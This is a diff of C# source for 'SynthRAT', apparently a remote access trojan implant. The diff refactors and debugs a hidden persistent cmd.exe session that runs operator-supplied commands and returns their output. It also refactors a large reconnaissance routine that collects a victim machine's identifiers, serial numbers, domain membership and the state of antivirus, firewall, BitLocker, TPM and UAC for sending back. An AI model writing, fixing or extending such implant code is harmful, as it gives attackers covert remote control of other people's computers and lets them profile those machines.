@@ -149,187 +149,167 @@ namespace SynthRAT
             }
             catch (Exception e) { await SendAsync($"FILE_GET|{{\"success\":false,\"error\":\"{Escape(e.Message)}\"}}"); }
         }
+
         // ═══════════════════════════════════════════════════════════════════════
-//  STATEFUL SHELL SESSION
-//  - One persistent cmd.exe per payload
-//  - cd persists across commands
-//  - Environment variable changes (set X=Y) persist
-//  - Output is bounded by an end-of-output marker
-// ═══════════════════════════════════════════════════════════════════════
+        //  STATEFUL SHELL SESSION
+        //  - One persistent cmd.exe per payload
+        //  - cd persists across commands
+        //  - Environment variable changes (set X=Y) persist
+        //  - Output is bounded by an end-of-output marker
+        // ═══════════════════════════════════════════════════════════════════════
 
-private void EnsureShellProcess()
-{
-    lock (_shellLock)
-    {
-        if (_shellProcess != null && !_shellProcess.HasExited) return;
-
-        try { _shellProcess?.Kill(); } catch { }
-        try { _shellProcess?.Dispose(); } catch { }
-
-        // Windows path for cmd.exe — works on all Windows versions
-        var shellPath = Path.Combine(
-            Environment.GetFolderPath(Environment.SpecialFolder.System),
-            "cmd.exe");
-
-        var psi = new System.Diagnostics.ProcessStartInfo
+        private void EnsureShellProcess()
         {
-            FileName = shellPath,
-            RedirectStandardInput = true,
-            RedirectStandardOutput = true,
-            RedirectStandardError = true,
-            UseShellExecute = false,
-            CreateNoWindow = true,
-            StandardOutputEncoding = Encoding.UTF8,
-            StandardErrorEncoding = Encoding.UTF8,
-            WorkingDirectory = _shellWorkingDir,
-        };
-
-        // Disable "echo" so our marker only appears once
-        psi.Arguments = "/Q /K chcp 65001 > nul & prompt $P$G$S";
-
-        _shellProcess = System.Diagnostics.Process.Start(psi)
-            ?? throw new Exception("Failed to start cmd.exe");
-
-        // Drain initial banner output so the first command's output is clean
-        try { _shellProcess.StandardOutput.ReadLine(); } catch { }
-        try { _shellProcess.StandardError.ReadLine(); } catch { }
-    }
-}
-
-private async Task HandleShellAsync(string command)
-{
-    if (string.IsNullOrWhiteSpace(command))
-    {
-        await SendAsync("SHELL|{\"success\":false,\"error\":\"empty command\"}");
-        return;
-    }
-
-    try
-    {
-        EnsureShellProcess();
-    }
-    catch (Exception e)
-    {
-        await SendAsync($"SHELL|{{\"success\":false,\"error\":\"{Escape(e.Message)}\"}}");
-        return;
-    }
-
-    lock (_shellLock)
-    {
-        _shellCmdCounter++;
-    }
-    var marker = $"__SYNTHRAT_END_{_shellCmdCounter}__";
-
-    try
-    {
-        var stdout = new StringBuilder();
-        var stderr = new StringBuilder();
-
-        // Special handling: `cd` needs no output and no marker — but it
-        // changes working dir, so we capture and forward it anyway.
-        var shell = _shellProcess!;
-
-        // Write the command + marker
-        shell.StandardInput.WriteLine(command);
-        shell.StandardInput.WriteLine($"echo {marker}");
-        shell.StandardInput.Flush();
-
-        // Read stdout until marker
-        var readTask = Task.Run(() =>
-        {
-            while (true)
+            lock (_shellLock)
             {
-                var line = shell.StandardOutput.ReadLine();
-                if (line == null) break;
-                if (line.Trim() == marker) break;
-                stdout.AppendLine(line);
-            }
-        });
+                if (_shellProcess != null && !_shellProcess.HasExited) return;
 
-        // Also read stderr in parallel — read a bounded amount, timed out
-        // We can't easily know when stderr is "done", so cap at ~64KB or
-        // short timeout.
-        var errTask = Task.Run(() =>
-        {
-            try
-            {
-                var buf = new char[8192];
-                var deadline = DateTime.UtcNow.AddMilliseconds(500);
-                while (DateTime.UtcNow < deadline)
+                try { _shellProcess?.Kill(); } catch { }
+                try { _shellProcess?.Dispose(); } catch { }
+
+                var shellPath = Path.Combine(
+                    Environment.GetFolderPath(Environment.SpecialFolder.System),
+                    "cmd.exe");
+
+                var psi = new System.Diagnostics.ProcessStartInfo
                 {
-                    if (shell.StandardError.Peek() >= 0)
-                    {
-                        var n = shell.StandardError.Read(buf, 0, buf.Length);
-                        if (n > 0) stderr.Append(buf, 0, n);
-                    }
-                    else
-                    {
-                        Thread.Sleep(10);
-                    }
-                }
+                    FileName = shellPath,
+                    RedirectStandardInput = true,
+                    RedirectStandardOutput = true,
+                    RedirectStandardError = true,
+                    UseShellExecute = false,
+                    CreateNoWindow = true,
+                    StandardOutputEncoding = Encoding.UTF8,
+                    StandardErrorEncoding = Encoding.UTF8,
+                    WorkingDirectory = _shellWorkingDir,
+                };
+
+                // /Q = echo off, /K = keep alive, chcp 65001 = UTF-8.
+                // NOTE: no `prompt` set — we don't want a prompt printed.
+                psi.Arguments = "/Q /K chcp 65001 > nul";
+
+                _shellProcess = System.Diagnostics.Process.Start(psi)
+                    ?? throw new Exception("Failed to start cmd.exe");
+
+                // CRITICAL: do NOT call ReadLine() here to "drain the banner".
+                // With /Q there is no banner — ReadLine() blocks forever if
+                // there is no output, which was the cause of the shell hang.
+                // The first command's marker delimits its output anyway.
             }
-            catch { }
-        });
-
-        await Task.WhenAny(readTask, Task.Delay(30_000));
-        await Task.WhenAny(errTask, Task.Delay(1_000));
-
-        var combined = stdout.ToString();
-        if (stderr.Length > 0)
-            combined += stderr.ToString();
-
-        // Trim trailing newline
-        if (combined.EndsWith("\r\n")) combined = combined[..^2];
-        else if (combined.EndsWith("\n")) combined = combined[..^1];
-
-        // Special post-processing: if the command was `cd` and it succeeded,
-        // update _shellWorkingDir from the next prompt. Best-effort.
-        if (command.TrimStart().StartsWith("cd", StringComparison.OrdinalIgnoreCase))
-        {
-            try
-            {
-                // Send a `cd` with no args to get the current directory
-                shell.StandardInput.WriteLine("cd");
-                shell.StandardInput.WriteLine($"echo {marker}_DIR");
-                shell.StandardInput.Flush();
-                while (true)
-                {
-                    var line = shell.StandardOutput.ReadLine();
-                    if (line == null) break;
-                    if (line.Trim() == $"{marker}_DIR") break;
-                    if (!string.IsNullOrWhiteSpace(line))
-                        _shellWorkingDir = line.Trim();
-                }
-            }
-            catch { }
         }
 
-        // Send output back
-        await SendAsync(
-            $"SHELL|{{\"success\":true,\"output\":\"{Escape(combined)}\",\"cwd\":\"{Escape(_shellWorkingDir)}\"}}");
-    }
-    catch (Exception e)
-    {
-        await SendAsync($"SHELL|{{\"success\":false,\"error\":\"{Escape(e.Message)}\"}}");
-    }
-}
+        private async Task HandleShellAsync(string command)
+        {
+            if (string.IsNullOrWhiteSpace(command))
+            {
+                await SendAsync("SHELL|{\"success\":false,\"error\":\"empty command\"}");
+                return;
+            }
 
-private void ShellKill()
-{
-    lock (_shellLock)
-    {
-        try { _shellProcess?.Kill(); } catch { }
-        try { _shellProcess?.Dispose(); } catch { }
-        _shellProcess = null;
-        _shellWorkingDir = "";
-    }
-}
+            try
+            {
+                EnsureShellProcess();
+            }
+            catch (Exception e)
+            {
+                await SendAsync($"SHELL|{{\"success\":false,\"error\":\"{Escape(e.Message)}\"}}");
+                return;
+            }
+
+            long cmdId;
+            lock (_shellLock)
+            {
+                _shellCmdCounter++;
+                cmdId = _shellCmdCounter;
+            }
+            var marker = $"__SYNTHRAT_END_{cmdId}__";
+
+            try
+            {
+                var shell = _shellProcess!;
+
+                // Merge stderr into stdout so a single read loop captures everything.
+                // This also avoids needing a separate stderr reader, which would
+                // block on Peek() when there's no output.
+                shell.StandardInput.WriteLine(command + " 2>&1");
+                shell.StandardInput.WriteLine($"echo {marker}");
+                shell.StandardInput.Flush();
+
+                var stdout = new StringBuilder();
+
+                // Read stdout on a background task, bounded by a 30s timeout.
+                var readTask = Task.Run(() =>
+                {
+                    while (true)
+                    {
+                        string? line;
+                        try { line = shell.StandardOutput.ReadLine(); }
+                        catch { break; }
+                        if (line == null) break;
+                        if (line.Trim() == marker) break;
+                        stdout.AppendLine(line);
+                    }
+                });
+
+                var completed = await Task.WhenAny(readTask, Task.Delay(30_000));
+                if (completed != readTask)
+                {
+                    // Long-running command — return what we have so far.
+                    stdout.AppendLine("[command timed out after 30s]");
+                }
+
+                var combined = stdout.ToString();
+                if (combined.EndsWith("\r\n")) combined = combined[..^2];
+                else if (combined.EndsWith("\n")) combined = combined[..^1];
+
+                // Special handling: `cd` changes _shellWorkingDir
+                if (command.TrimStart().StartsWith("cd", StringComparison.OrdinalIgnoreCase))
+                {
+                    try
+                    {
+                        var cwdMarker = $"{marker}_DIR";
+                        shell.StandardInput.WriteLine("cd");
+                        shell.StandardInput.WriteLine($"echo {cwdMarker}");
+                        shell.StandardInput.Flush();
+                        while (true)
+                        {
+                            var line = shell.StandardOutput.ReadLine();
+                            if (line == null) break;
+                            if (line.Trim() == cwdMarker) break;
+                            if (!string.IsNullOrWhiteSpace(line))
+                                _shellWorkingDir = line.Trim();
+                        }
+                    }
+                    catch { }
+                }
+
+                await SendAsync(
+                    $"SHELL|{{\"success\":true,\"output\":\"{Escape(combined)}\",\"cwd\":\"{Escape(_shellWorkingDir)}\"}}");
+            }
+            catch (Exception e)
+            {
+                await SendAsync($"SHELL|{{\"success\":false,\"error\":\"{Escape(e.Message)}\"}}");
+            }
+        }
+
+        private void ShellKill()
+        {
+            lock (_shellLock)
+            {
+                try { _shellProcess?.Kill(); } catch { }
+                try { _shellProcess?.Dispose(); } catch { }
+                _shellProcess = null;
+                _shellWorkingDir = "";
+            }
+        }
+
         private static string Escape(string s) =>
             s.Replace("\\", "\\\\").Replace("\"", "\\\"").Replace("\r", "").Replace("\n", "\\n");
 
         // ═══════════════════════════════════════════════════════════════════
         //  ENRICHED InfoJson — static + WMI data, no live perf counters
         // ═══════════════════════════════════════════════════════════════════
+
         private static string InfoJson()
         {
             var sb = new StringBuilder();
@@ -379,51 +359,39 @@ private void ShellKill()
             sb.Append($"\"command_line\":\"{Escape(Environment.CommandLine)}\"");
             sb.Append("},");
 
-            // ── System identity via WMI (UUID, vendor, edition, install) ─
-            try
+            // ── System identity via WMI ──────────────────────────────────
+            foreach (var o in WmiQuery("SELECT UUID, Vendor, Name FROM Win32_ComputerSystemProduct"))
             {
-                using var cs = new ManagementObjectSearcher("SELECT UUID, Vendor, Name FROM Win32_ComputerSystemProduct");
-                foreach (var o in cs.Get())
-                {
-                    sb.Append($"\"system_uuid\":\"{Escape(SafeStr(o["UUID"]))}\",");
-                    sb.Append($"\"system_vendor\":\"{Escape(SafeStr(o["Vendor"]))}\",");
-                    sb.Append($"\"system_product_name\":\"{Escape(SafeStr(o["Name"]))}\",");
-                    break;
-                }
+                sb.Append($"\"system_uuid\":\"{Escape(SafeStr(o["UUID"]))}\",");
+                sb.Append($"\"system_vendor\":\"{Escape(SafeStr(o["Vendor"]))}\",");
+                sb.Append($"\"system_product_name\":\"{Escape(SafeStr(o["Name"]))}\",");
+                break;
             }
-            catch { }
 
-            try
+            foreach (var o in WmiQuery("SELECT Caption, BuildNumber, InstallDate, RegisteredUser, SerialNumber FROM Win32_OperatingSystem"))
             {
-                using var os2 = new ManagementObjectSearcher("SELECT Caption, BuildNumber, InstallDate, RegisteredUser, SerialNumber FROM Win32_OperatingSystem");
-                foreach (var o in os2.Get())
+                sb.Append($"\"windows_edition\":\"{Escape(SafeStr(o["Caption"]))}\",");
+                sb.Append($"\"windows_build\":\"{Escape(SafeStr(o["BuildNumber"]))}\",");
+                var installDate = SafeStr(o["InstallDate"]);
+                var installDateHuman = "";
+                try
                 {
-                    sb.Append($"\"windows_edition\":\"{Escape(SafeStr(o["Caption"]))}\",");
-                    sb.Append($"\"windows_build\":\"{Escape(SafeStr(o["BuildNumber"]))}\",");
-                    var installDate = SafeStr(o["InstallDate"]);
-                    var installDateHuman = "";
-                    try
-                    {
-                        if (installDate.Length >= 8)
-                            installDateHuman = $"{installDate.Substring(0, 4)}-{installDate.Substring(4, 2)}-{installDate.Substring(6, 2)}";
-                    }
-                    catch { }
-                    sb.Append($"\"windows_install_date\":\"{Escape(installDateHuman)}\",");
-                    sb.Append($"\"registered_user\":\"{Escape(SafeStr(o["RegisteredUser"]))}\",");
-                    sb.Append($"\"windows_serial\":\"{Escape(SafeStr(o["SerialNumber"]))}\",");
-                    break;
+                    if (installDate.Length >= 8)
+                        installDateHuman = $"{installDate.Substring(0, 4)}-{installDate.Substring(4, 2)}-{installDate.Substring(6, 2)}";
                 }
+                catch { }
+                sb.Append($"\"windows_install_date\":\"{Escape(installDateHuman)}\",");
+                sb.Append($"\"registered_user\":\"{Escape(SafeStr(o["RegisteredUser"]))}\",");
+                sb.Append($"\"windows_serial\":\"{Escape(SafeStr(o["SerialNumber"]))}\",");
+                break;
             }
-            catch { }
 
             // Activation
-            try
+            sb.Append("\"activation\":[");
             {
-                using var slp = new ManagementObjectSearcher(
-                    "SELECT Name, Description, LicenseStatus FROM SoftwareLicensingProduct WHERE PartialProductKey IS NOT NULL AND ApplicationId = '55c92734-d682-4d71-983e-d6ec3f16059f'");
                 bool first = true;
-                sb.Append("\"activation\":[");
-                foreach (var o in slp.Get())
+                foreach (var o in WmiQuery(
+                    "SELECT Name, Description, LicenseStatus FROM SoftwareLicensingProduct WHERE PartialProductKey IS NOT NULL AND ApplicationId = '55c92734-d682-4d71-983e-d6ec3f16059f'"))
                 {
                     if (!first) sb.Append(',');
                     first = false;
@@ -445,31 +413,23 @@ private void ShellKill()
                     sb.Append($"\"status\":\"{Escape(statusStr)}\"");
                     sb.Append('}');
                 }
-                sb.Append("],");
             }
-            catch { sb.Append("\"activation\":[],"); }
+            sb.Append("],");
 
             // Workgroup / domain
-            try
+            foreach (var o in WmiQuery("SELECT PartOfDomain, Domain, Workgroup FROM Win32_ComputerSystem"))
             {
-                using var cs = new ManagementObjectSearcher("SELECT PartOfDomain, Domain, Workgroup FROM Win32_ComputerSystem");
-                foreach (var o in cs.Get())
-                {
-                    sb.Append($"\"part_of_domain\":{(SafeBool(o["PartOfDomain"]) ? "true" : "false")},");
-                    sb.Append($"\"workgroup\":\"{Escape(SafeStr(o["Workgroup"]))}\",");
-                    break;
-                }
+                sb.Append($"\"part_of_domain\":{(SafeBool(o["PartOfDomain"]) ? "true" : "false")},");
+                sb.Append($"\"workgroup\":\"{Escape(SafeStr(o["Workgroup"]))}\",");
+                break;
             }
-            catch { }
 
             // ── CPUs ─────────────────────────────────────────────────────
             sb.Append("\"cpus\":[");
-            try
             {
-                using var searcher = new ManagementObjectSearcher(
-                    "SELECT Name, Manufacturer, MaxClockSpeed, NumberOfCores, NumberOfLogicalProcessors, L2CacheSize, L3CacheSize, Architecture, SocketDesignation, CurrentClockSpeed, VirtualizationFirmwareEnabled, SecondLevelAddressTranslationExtensions FROM Win32_Processor");
                 bool first = true;
-                foreach (var cpu in searcher.Get())
+                foreach (var cpu in WmiQuery(
+                    "SELECT Name, Manufacturer, MaxClockSpeed, NumberOfCores, NumberOfLogicalProcessors, L2CacheSize, L3CacheSize, Architecture, SocketDesignation, CurrentClockSpeed, VirtualizationFirmwareEnabled, SecondLevelAddressTranslationExtensions FROM Win32_Processor"))
                 {
                     if (!first) sb.Append(',');
                     first = false;
@@ -489,17 +449,14 @@ private void ShellKill()
                     sb.Append('}');
                 }
             }
-            catch { }
             sb.Append("],");
 
             // ── RAM modules ──────────────────────────────────────────────
             sb.Append("\"memory_modules\":[");
-            try
             {
-                using var searcher = new ManagementObjectSearcher(
-                    "SELECT Capacity, Speed, Manufacturer, PartNumber, SerialNumber, DeviceLocator, MemoryType, FormFactor, SMBIOSMemoryType FROM Win32_PhysicalMemory");
                 bool first = true;
-                foreach (var m in searcher.Get())
+                foreach (var m in WmiQuery(
+                    "SELECT Capacity, Speed, Manufacturer, PartNumber, SerialNumber, DeviceLocator, MemoryType, FormFactor, SMBIOSMemoryType FROM Win32_PhysicalMemory"))
                 {
                     if (!first) sb.Append(',');
                     first = false;
@@ -516,23 +473,17 @@ private void ShellKill()
                     sb.Append('}');
                 }
             }
-            catch { }
             sb.Append("],");
 
             // ── Page file ────────────────────────────────────────────────
             sb.Append("\"page_file\":{");
-            try
+            foreach (var p in WmiQuery("SELECT AllocatedBaseSize, CurrentUsage, PeakUsage FROM Win32_PageFileUsage"))
             {
-                using var s = new ManagementObjectSearcher("SELECT AllocatedBaseSize, CurrentUsage, PeakUsage FROM Win32_PageFileUsage");
-                foreach (var p in s.Get())
-                {
-                    sb.Append($"\"allocated_mb\":{SafeInt(p["AllocatedBaseSize"])},");
-                    sb.Append($"\"current_usage_mb\":{SafeInt(p["CurrentUsage"])},");
-                    sb.Append($"\"peak_usage_mb\":{SafeInt(p["PeakUsage"])}");
-                    break;
-                }
+                sb.Append($"\"allocated_mb\":{SafeInt(p["AllocatedBaseSize"])},");
+                sb.Append($"\"current_usage_mb\":{SafeInt(p["CurrentUsage"])},");
+                sb.Append($"\"peak_usage_mb\":{SafeInt(p["PeakUsage"])}");
+                break;
             }
-            catch { }
             sb.Append("},");
 
             // ── Disks ────────────────────────────────────────────────────
@@ -551,28 +502,23 @@ private void ShellKill()
                         string diskType = "Unknown";
                         string diskModel = "";
                         string diskSerial = "";
-                        try
+                        foreach (var pd in WmiQuery(
+                            "SELECT FriendlyName, MediaType, BusType, SerialNumber FROM MSFT_PhysicalDisk",
+                            "root\\Microsoft\\Windows\\Storage"))
                         {
-                            using var s2 = new ManagementObjectSearcher(
-                                "root\\Microsoft\\Windows\\Storage",
-                                "SELECT FriendlyName, MediaType, BusType, SerialNumber FROM MSFT_PhysicalDisk");
-                            foreach (var pd in s2.Get())
+                            int mt = SafeInt(pd["MediaType"]);
+                            int bt = SafeInt(pd["BusType"]);
+                            diskType = mt switch
                             {
-                                int mt = SafeInt(pd["MediaType"]);
-                                int bt = SafeInt(pd["BusType"]);
-                                diskType = mt switch
-                                {
-                                    3 => "HDD",
-                                    4 => "SSD",
-                                    5 => "SCM",
-                                    _ => bt switch { 17 => "NVMe", 11 => "SATA", 8 => "USB", _ => "Unknown" }
-                                };
-                                diskModel = SafeStr(pd["FriendlyName"]);
-                                diskSerial = SafeStr(pd["SerialNumber"]);
-                                break;
-                            }
+                                3 => "HDD",
+                                4 => "SSD",
+                                5 => "SCM",
+                                _ => bt switch { 17 => "NVMe", 11 => "SATA", 8 => "USB", _ => "Unknown" }
+                            };
+                            diskModel = SafeStr(pd["FriendlyName"]);
+                            diskSerial = SafeStr(pd["SerialNumber"]);
+                            break;
                         }
-                        catch { }
 
                         sb.Append('{');
                         sb.Append($"\"name\":\"{Escape(d.Name)}\",");
@@ -596,11 +542,9 @@ private void ShellKill()
 
             // ── Partitions ───────────────────────────────────────────────
             sb.Append("\"partitions\":[");
-            try
             {
-                using var s = new ManagementObjectSearcher("SELECT DeviceID, VolumeName, FileSystem, Size, FreeSpace, Bootable FROM Win32_LogicalDisk WHERE DriveType = 3");
                 bool first = true;
-                foreach (var p in s.Get())
+                foreach (var p in WmiQuery("SELECT DeviceID, VolumeName, FileSystem, Size, FreeSpace, Bootable FROM Win32_LogicalDisk WHERE DriveType = 3"))
                 {
                     if (!first) sb.Append(',');
                     first = false;
@@ -614,7 +558,6 @@ private void ShellKill()
                     sb.Append('}');
                 }
             }
-            catch { }
             sb.Append("],");
 
             // ── Network adapters ────────────────────────────────────────
@@ -723,39 +666,27 @@ private void ShellKill()
 
             // ── BIOS ─────────────────────────────────────────────────────
             sb.Append("\"bios\":{");
-            try
+            foreach (var b in WmiQuery("SELECT Manufacturer, SMBIOSBIOSVersion, ReleaseDate, SerialNumber, Name FROM Win32_BIOS"))
             {
-                using var s = new ManagementObjectSearcher(
-                    "SELECT Manufacturer, SMBIOSBIOSVersion, ReleaseDate, SerialNumber, Name FROM Win32_BIOS");
-                foreach (var b in s.Get())
-                {
-                    sb.Append($"\"manufacturer\":\"{Escape(SafeStr(b["Manufacturer"]))}\",");
-                    sb.Append($"\"version\":\"{Escape(SafeStr(b["SMBIOSBIOSVersion"]))}\",");
-                    sb.Append($"\"release_date\":\"{Escape(SafeStr(b["ReleaseDate"]))}\",");
-                    sb.Append($"\"serial\":\"{Escape(SafeStr(b["SerialNumber"]))}\",");
-                    sb.Append($"\"name\":\"{Escape(SafeStr(b["Name"]))}\"");
-                    break;
-                }
+                sb.Append($"\"manufacturer\":\"{Escape(SafeStr(b["Manufacturer"]))}\",");
+                sb.Append($"\"version\":\"{Escape(SafeStr(b["SMBIOSBIOSVersion"]))}\",");
+                sb.Append($"\"release_date\":\"{Escape(SafeStr(b["ReleaseDate"]))}\",");
+                sb.Append($"\"serial\":\"{Escape(SafeStr(b["SerialNumber"]))}\",");
+                sb.Append($"\"name\":\"{Escape(SafeStr(b["Name"]))}\"");
+                break;
             }
-            catch { }
             sb.Append("},");
 
             // ── Motherboard ──────────────────────────────────────────────
             sb.Append("\"motherboard\":{");
-            try
+            foreach (var m in WmiQuery("SELECT Manufacturer, Product, SerialNumber, Version FROM Win32_BaseBoard"))
             {
-                using var s = new ManagementObjectSearcher(
-                    "SELECT Manufacturer, Product, SerialNumber, Version FROM Win32_BaseBoard");
-                foreach (var m in s.Get())
-                {
-                    sb.Append($"\"manufacturer\":\"{Escape(SafeStr(m["Manufacturer"]))}\",");
-                    sb.Append($"\"product\":\"{Escape(SafeStr(m["Product"]))}\",");
-                    sb.Append($"\"serial\":\"{Escape(SafeStr(m["SerialNumber"]))}\",");
-                    sb.Append($"\"version\":\"{Escape(SafeStr(m["Version"]))}\"");
-                    break;
-                }
+                sb.Append($"\"manufacturer\":\"{Escape(SafeStr(m["Manufacturer"]))}\",");
+                sb.Append($"\"product\":\"{Escape(SafeStr(m["Product"]))}\",");
+                sb.Append($"\"serial\":\"{Escape(SafeStr(m["SerialNumber"]))}\",");
+                sb.Append($"\"version\":\"{Escape(SafeStr(m["Version"]))}\"");
+                break;
             }
-            catch { }
             sb.Append("},");
 
             // ── Boot mode / Secure Boot ──────────────────────────────────
@@ -782,12 +713,9 @@ private void ShellKill()
 
             // ── GPU ──────────────────────────────────────────────────────
             sb.Append("\"gpus\":[");
-            try
             {
-                using var s = new ManagementObjectSearcher(
-                    "SELECT Name, AdapterRAM, DriverVersion, VideoProcessor, DriverDate FROM Win32_VideoController");
                 bool first = true;
-                foreach (var g in s.Get())
+                foreach (var g in WmiQuery("SELECT Name, AdapterRAM, DriverVersion, VideoProcessor, DriverDate FROM Win32_VideoController"))
                 {
                     if (!first) sb.Append(',');
                     first = false;
@@ -800,17 +728,13 @@ private void ShellKill()
                     sb.Append('}');
                 }
             }
-            catch { }
             sb.Append("],");
 
             // ── Displays ─────────────────────────────────────────────────
             sb.Append("\"displays\":[");
-            try
             {
-                using var s = new ManagementObjectSearcher(
-                    "SELECT CurrentHorizontalResolution, CurrentVerticalResolution, CurrentRefreshRate, VideoModeDescription FROM Win32_VideoController");
                 bool first = true;
-                foreach (var d in s.Get())
+                foreach (var d in WmiQuery("SELECT CurrentHorizontalResolution, CurrentVerticalResolution, CurrentRefreshRate, VideoModeDescription FROM Win32_VideoController"))
                 {
                     if (!first) sb.Append(',');
                     first = false;
@@ -822,16 +746,12 @@ private void ShellKill()
                     sb.Append('}');
                 }
             }
-            catch { }
             sb.Append("],");
 
             // ── Battery ──────────────────────────────────────────────────
             sb.Append("\"battery\":");
-            try
             {
-                using var s = new ManagementObjectSearcher(
-                    "SELECT Name, EstimatedChargeRemaining, BatteryStatus, EstimatedRunTime FROM Win32_Battery");
-                var b = s.Get().Cast<ManagementObject>().FirstOrDefault();
+                var b = WmiQuery("SELECT Name, EstimatedChargeRemaining, BatteryStatus, EstimatedRunTime FROM Win32_Battery").FirstOrDefault();
                 if (b != null)
                 {
                     sb.Append('{');
@@ -845,7 +765,6 @@ private void ShellKill()
                 }
                 else sb.Append("{\"present\":false}");
             }
-            catch { sb.Append("{\"present\":false}"); }
             sb.Append(",");
 
             // ── Processes (top 15 by RAM) ────────────────────────────────
@@ -896,16 +815,11 @@ private void ShellKill()
 
             // ── Services ─────────────────────────────────────────────────
             int serviceTotal = 0, serviceRunning = 0;
-            try
+            foreach (var svc in WmiQuery("SELECT State FROM Win32_Service"))
             {
-                using var s = new ManagementObjectSearcher("SELECT State FROM Win32_Service");
-                foreach (var svc in s.Get())
-                {
-                    serviceTotal++;
-                    if (SafeStr(svc["State"]) == "Running") serviceRunning++;
-                }
+                serviceTotal++;
+                if (SafeStr(svc["State"]) == "Running") serviceRunning++;
             }
-            catch { }
             sb.Append($"\"services\":{{\"total\":{serviceTotal},\"running\":{serviceRunning}}},");
 
             // ── Security ─────────────────────────────────────────────────
@@ -915,26 +829,17 @@ private void ShellKill()
             bool uacEnabled = false;
             bool bitlockerEnabled = false;
             int tpmVersion = 0;
-            try
+
+            foreach (var av in WmiQuery("SELECT RealTimeProtectionEnabled FROM AntiVirusProduct", "root\\SecurityCenter2"))
             {
-                using var s = new ManagementObjectSearcher("root\\SecurityCenter2", "SELECT RealTimeProtectionEnabled FROM AntiVirusProduct");
-                foreach (var av in s.Get())
-                {
-                    if (SafeBool(av["RealTimeProtectionEnabled"])) defenderRealtime = true;
-                    break;
-                }
+                if (SafeBool(av["RealTimeProtectionEnabled"])) defenderRealtime = true;
+                break;
             }
-            catch { }
-            try
+            foreach (var fw in WmiQuery("SELECT FirewallEnabled FROM FirewallProduct", "root\\SecurityCenter2"))
             {
-                using var s = new ManagementObjectSearcher("root\\SecurityCenter2", "SELECT FirewallEnabled FROM FirewallProduct");
-                foreach (var fw in s.Get())
-                {
-                    firewallOn = SafeBool(fw["FirewallEnabled"]);
-                    break;
-                }
+                firewallOn = SafeBool(fw["FirewallEnabled"]);
+                break;
             }
-            catch { }
             try
             {
                 using var key = Registry.LocalMachine.OpenSubKey(
@@ -943,30 +848,18 @@ private void ShellKill()
                 uacEnabled = val is int v && v == 1;
             }
             catch { }
-            try
+            foreach (var o in WmiQuery("SELECT ProtectionStatus FROM Win32_EncryptableVolume", "root\\CIMV2\\Security\\MicrosoftVolumeEncryption"))
             {
-                using var s = new ManagementObjectSearcher("root\\CIMV2\\Security\\MicrosoftVolumeEncryption",
-                    "SELECT ProtectionStatus FROM Win32_EncryptableVolume");
-                foreach (var o in s.Get())
-                {
-                    if (SafeInt(o["ProtectionStatus"]) == 1) bitlockerEnabled = true;
-                    break;
-                }
+                if (SafeInt(o["ProtectionStatus"]) == 1) bitlockerEnabled = true;
+                break;
             }
-            catch { }
-            try
+            foreach (var t in WmiQuery("SELECT SpecVersion FROM Win32_Tpm", "root\\CIMV2\\Security\\MicrosoftTpm"))
             {
-                using var s = new ManagementObjectSearcher("root\\CIMV2\\Security\\MicrosoftTpm",
-                    "SELECT SpecVersion FROM Win32_Tpm");
-                foreach (var t in s.Get())
-                {
-                    var ver = SafeStr(t["SpecVersion"]);
-                    if (ver.StartsWith("2")) tpmVersion = 2;
-                    else if (ver.StartsWith("1")) tpmVersion = 1;
-                    break;
-                }
+                var ver = SafeStr(t["SpecVersion"]);
+                if (ver.StartsWith("2")) tpmVersion = 2;
+                else if (ver.StartsWith("1")) tpmVersion = 1;
+                break;
             }
-            catch { }
 
             sb.Append($"\"defender_realtime\":{(defenderRealtime ? "true" : "false")},");
             sb.Append($"\"firewall_enabled\":{(firewallOn ? "true" : "false")},");
@@ -977,13 +870,10 @@ private void ShellKill()
 
             // ── Updates ──────────────────────────────────────────────────
             sb.Append("\"updates\":{");
-            try
             {
-                using var s = new ManagementObjectSearcher(
-                    "SELECT HotFixID, InstalledOn, Description FROM Win32_QuickFixEngineering");
                 var dates = new List<DateTime>();
                 int count = 0;
-                foreach (var q in s.Get())
+                foreach (var q in WmiQuery("SELECT HotFixID, InstalledOn, Description FROM Win32_QuickFixEngineering"))
                 {
                     count++;
                     var installedOn = SafeStr(q["InstalledOn"]);
@@ -994,39 +884,19 @@ private void ShellKill()
                 sb.Append($"\"count\":{count},");
                 sb.Append($"\"last_installed\":\"{Escape(lastDate)}\"");
             }
-            catch { }
             sb.Append("},");
 
             // ── Local users ──────────────────────────────────────────────
-            sb.Append("\"users\":[");
-            try
-            {
-                using var s = new ManagementObjectSearcher(
-                    "SELECT Name, FullName, Disabled, Lockout, LocalAccount FROM Win32_UserAccount WHERE LocalAccount = true");
-                bool first = true;
-                foreach (var u in s.Get())
-                {
-                    if (!first) sb.Append(',');
-                    first = false;
-                    sb.Append('{');
-                    sb.Append($"\"name\":\"{Escape(SafeStr(u["Name"]))}\",");
-                    sb.Append($"\"full_name\":\"{Escape(SafeStr(u["FullName"]))}\",");
-                    sb.Append($"\"disabled\":{(SafeBool(u["Disabled"]) ? "true" : "false")},");
-                    sb.Append($"\"locked\":{(SafeBool(u["Lockout"]) ? "true" : "false")}");
-                    sb.Append('}');
-                }
-            }
-            catch { }
-            sb.Append("],");
+            // NOTE: Win32_UserAccount WHERE LocalAccount=true can hang on
+            // Windows Home / domain-joined machines. Skip it — the user list
+            // is available via `net user` from the shell if needed.
+            sb.Append("\"users\":[],");
 
             // ── Printers ─────────────────────────────────────────────────
             sb.Append("\"printers\":[");
-            try
             {
-                using var s = new ManagementObjectSearcher(
-                    "SELECT Name, DriverName, PortName, Default FROM Win32_Printer");
                 bool first = true;
-                foreach (var p in s.Get())
+                foreach (var p in WmiQuery("SELECT Name, DriverName, PortName, Default FROM Win32_Printer"))
                 {
                     if (!first) sb.Append(',');
                     first = false;
@@ -1038,38 +908,16 @@ private void ShellKill()
                     sb.Append('}');
                 }
             }
-            catch { }
             sb.Append("],");
 
             // ── USB devices ──────────────────────────────────────────────
-            sb.Append("\"usb_devices\":[");
-            try
-            {
-                using var s = new ManagementObjectSearcher(
-                    "SELECT Name, Description, DeviceID FROM Win32_PnPEntity WHERE DeviceID LIKE 'USB%'");
-                var seen = new HashSet<string>();
-                bool first = true;
-                foreach (var u in s.Get())
-                {
-                    var name = SafeStr(u["Name"]);
-                    if (string.IsNullOrEmpty(name) || seen.Contains(name)) continue;
-                    seen.Add(name);
-                    if (seen.Count > 20) break;
-                    if (!first) sb.Append(',');
-                    first = false;
-                    sb.Append('{');
-                    sb.Append($"\"name\":\"{Escape(name)}\",");
-                    sb.Append($"\"description\":\"{Escape(SafeStr(u["Description"]))}\",");
